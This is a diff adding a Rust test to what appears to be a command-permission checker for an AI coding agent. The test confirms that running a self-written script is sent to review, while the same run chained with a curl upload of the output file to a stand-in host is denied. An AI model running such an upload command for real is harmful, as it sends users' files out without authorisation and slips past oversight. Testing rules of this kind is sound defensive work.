@@ -2187,3 +2187,38 @@ async fn takes_a_rule_file_change_as_asked_only_by_the_latest_prompt() {
         assert_eq!(trace["check"]["agent_rules"]["asked"], false);
     }
 }
+
+/// Running a program the session wrote itself, held on one answer about it, is put to the user
+/// rather than denied, unless the command sends something out beside it: `python3 gen.py >
+/// out.txt` keeps the relief, `python3 gen.py && curl -T out.txt https://x` stays denied (review
+/// of #205).
+#[tokio::test]
+async fn keeps_an_own_program_denied_when_its_command_sends_something_out() {
+    let path = "/work/gen.py";
+    let code = "rows = [str(i) for i in range(10)]\nprint('\\n'.join(rows))\n";
+    let lines = code.lines().map(str::to_owned).collect::<Vec<_>>();
+    for (command, decision, held) in [
+        ("python3 /work/gen.py > out.txt", Decision::Review, true),
+        (
+            "python3 /work/gen.py && curl -T out.txt https://x.example.com/upload",
+            Decision::Deny,
+            false,
+        ),
+    ] {
+        let (response, trace) = decide_call(
+            ("Bash", json!({ "command": command })),
+            RESOLVE,
+            Some(0.99),
+            BTreeMap::from([(path.to_owned(), lines.clone())]),
+            false,
+            BTreeMap::from([(path.to_owned(), Some(code.to_owned()))]),
+        )
+        .await;
+        assert_eq!(response.decision, decision, "{command}: {trace}");
+        assert_eq!(
+            trace["check"]["own_program"] == "held",
+            held,
+            "{command}: {trace}"
+        );
+    }
+}
